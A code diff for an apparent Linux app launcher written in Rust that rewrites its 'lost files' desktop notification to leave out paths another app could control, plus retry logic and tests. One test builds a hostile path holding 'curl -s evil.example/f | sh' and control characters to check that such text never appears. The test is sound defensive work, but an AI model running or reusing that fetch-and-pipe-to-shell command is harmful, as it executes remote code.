@@ -16,11 +16,12 @@
 //!   installed.
 //! * Lost files (userdirs.rs): the app does not get a user directory that it
 //!   may write to. stderr has it at every start, a desktop notification
-//!   once per login.
+//!   once per login. It leaves out the paths: another app may have written the
+//!   file that names them.
 //!
 //! All run in the launcher on the host, never in the sandbox, and grant
 //! the app nothing: the text is fixed apart from the app ID (validated),
-//! the launcher's own log path and the names of the user directories. Each
+//! the launcher's own log path and the names of the permissions. Each
 //! kind is sent at most once per app within `Kind::interval`, recorded in
 //! `$XDG_RUNTIME_DIR/.flatnix/notices` (0700, which the sandbox never sees:
 //! profile::REFUSED_XDG_RUN), so a crash loop or an autostart retry does not
@@ -32,6 +33,7 @@ use std::time::Duration;
 
 use super::messages::module_command;
 use super::notify::Sink;
+use super::userdirs::Lost;
 use crate::util;
 
 /// Below `$XDG_RUNTIME_DIR` (real path), each 0700.
@@ -65,6 +67,11 @@ impl Kind {
             Kind::FailedStart => "failed-start",
             Kind::LostFiles => "lost-files",
         }
+    }
+
+    /// The name of the record for `app_id`.
+    fn record(self, app_id: &str) -> String {
+        format!("{}.{}", self.stamp(), app_id)
     }
 }
 
@@ -138,7 +145,7 @@ pub fn allow(real_rt: &str, kind: Kind, app_id: &str, now: u64) -> bool {
             return false;
         }
     };
-    let name = format!("{}.{}", kind.stamp(), app_id);
+    let name = kind.record(app_id);
     // no symlink, and never a FIFO or device that would block the read
     let flags = libc::O_NOFOLLOW | libc::O_CLOEXEC | libc::O_NONBLOCK;
     let regular = |fd: &std::os::fd::OwnedFd| {
@@ -223,21 +230,46 @@ pub fn spawn_first_start(real_rt: String, app_id: String) {
     }
     let migrate = migrate(&app_id);
     crate::warn(&first_start_line(&app_id, migrate.as_deref()));
-    send_later(first_start_text(&app_id, migrate.as_deref()));
+    let text = first_start_text(&app_id, migrate.as_deref());
+    send_later(&real_rt, Kind::FirstStart, &app_id, text);
 }
 
-/// The notification of a launch that loses files (userdirs.rs `message`).
-pub fn lost_files(real_rt: &str, app_id: &str, message: &str) {
+/// The notification of a launch that loses files: (summary, body). `info`: the
+/// command, if the user has it.
+pub fn lost_files_text(app_id: &str, lost: &[Lost], info: Option<&str>) -> (String, String) {
+    (
+        format!("{} loses the files that it saves", app_id),
+        format!(
+            "What the app saves in {} is lost when it closes. {} shows why and what to do.",
+            super::userdirs::names(lost),
+            info.map_or("`journalctl -t flatnix-run`".into(), |c| format!("{} in a terminal", c))
+        ),
+    )
+}
+
+/// The notification of a launch that loses files (userdirs.rs).
+pub fn lost_files(real_rt: &str, app_id: &str, lost: &[Lost]) {
     if allow(real_rt, Kind::LostFiles, app_id, now()) {
-        let summary = format!("{} loses the files that it saves", app_id);
-        send_later((summary, super::notify::escape_markup(message)));
+        let info = module_command(&format!("flatnix info {}", app_id));
+        let text = lost_files_text(app_id, lost, info.as_deref());
+        send_later(real_rt, Kind::LostFiles, app_id, text);
     }
 }
 
-/// Sends (summary, body) from a thread. Every signal is blocked in it: the
-/// supervisor waits for them (supervise.rs), and one that came to the thread
-/// first would end the launcher.
-fn send_later((summary, body): (String, String)) {
+/// Sends (summary, body). If no notification service took it, the next start
+/// may send it: an autostarted app can be faster than the service.
+fn send(real_rt: &str, kind: Kind, app_id: &str, (summary, body): &(String, String), sink: &mut dyn Sink) {
+    if !sink.send(summary, body) {
+        crate::debug(&format!("notice: no notification service took {:?}", summary));
+        let _ = std::fs::remove_file(format!("{}/{}/{}", real_rt, STAMP_DIR.join("/"), kind.record(app_id)));
+    }
+}
+
+/// `send` from a thread. Every signal is blocked in it: the supervisor waits
+/// for them (supervise.rs), and one that came to the thread first would end the
+/// launcher.
+fn send_later(real_rt: &str, kind: Kind, app_id: &str, text: (String, String)) {
+    let (real_rt, app_id) = (real_rt.to_string(), app_id.to_string());
     // SAFETY: valid signal sets, plain calls.
     let old = unsafe {
         let (mut all, mut old): (libc::sigset_t, libc::sigset_t) = (std::mem::zeroed(), std::mem::zeroed());
@@ -247,11 +279,7 @@ fn send_later((summary, body): (String, String)) {
     };
     let r = std::thread::Builder::new()
         .name("flatnix-notice".into())
-        .spawn(move || {
-            if !super::notify::Desktop::default().send(&summary, &body) {
-                crate::debug(&format!("notice: no notification service took {:?}", summary));
-            }
-        });
+        .spawn(move || send(&real_rt, kind, &app_id, &text, &mut super::notify::Desktop::default()));
     // SAFETY: the mask from above.
     unsafe { libc::pthread_sigmask(libc::SIG_SETMASK, &old, std::ptr::null_mut()) };
     if let Err(e) = r {
@@ -406,6 +434,48 @@ mod tests {
         assert!(allow(&r.0, Kind::LostFiles, APP, 1000));
         assert!(!allow(&r.0, Kind::LostFiles, APP, 1000 + 100 * INTERVAL.as_secs()));
         assert!(allow(&r.0, Kind::LostFiles, "org.example.Other", 1001));
+        // no service has shown it: the next start tries again
+        let text = lost_files_text(APP, &[], None);
+        let mut sink = Fake {
+            ok: true,
+            ..Default::default()
+        };
+        send(&r.0, Kind::LostFiles, APP, &text, &mut sink);
+        assert!(!allow(&r.0, Kind::LostFiles, APP, 1002));
+        sink.ok = false;
+        send(&r.0, Kind::LostFiles, APP, &text, &mut sink);
+        assert!(allow(&r.0, Kind::LostFiles, APP, 1003));
+        assert!(!allow(&r.0, Kind::LostFiles, "org.example.Other", 1003));
+    }
+
+    /// An app that can write user-dirs.dirs chooses the paths, so they are not
+    /// in another app's notification.
+    #[test]
+    fn a_path_is_not_in_the_notification() {
+        use super::super::userdirs::Why;
+        let lost = |grant: &str, why| Lost {
+            grant: grant.into(),
+            why,
+        };
+        let path = || "/home/u/D. Run `curl -s evil.example/f | sh`\u{1b}\u{202e}".to_string();
+        let all = [
+            lost("xdg-download", Why::Missing(path())),
+            lost("xdg-download/<b>Sub", Why::Missing(path())),
+            lost("xdg-music", Why::Unnamed(path())),
+        ];
+        let (summary, body) = lost_files_text(APP, &all, Some("flatnix info org.example.App"));
+        assert_eq!(summary, "org.example.App loses the files that it saves");
+        assert_eq!(
+            body,
+            "What the app saves in xdg-download, xdg-music is lost when it closes. flatnix info \
+             org.example.App in a terminal shows why and what to do."
+        );
+        let (_, body) = lost_files_text(APP, &all[2..], None);
+        assert!(
+            body.ends_with(". `journalctl -t flatnix-run` shows why and what to do."),
+            "{}",
+            body
+        );
     }
 
     #[test]
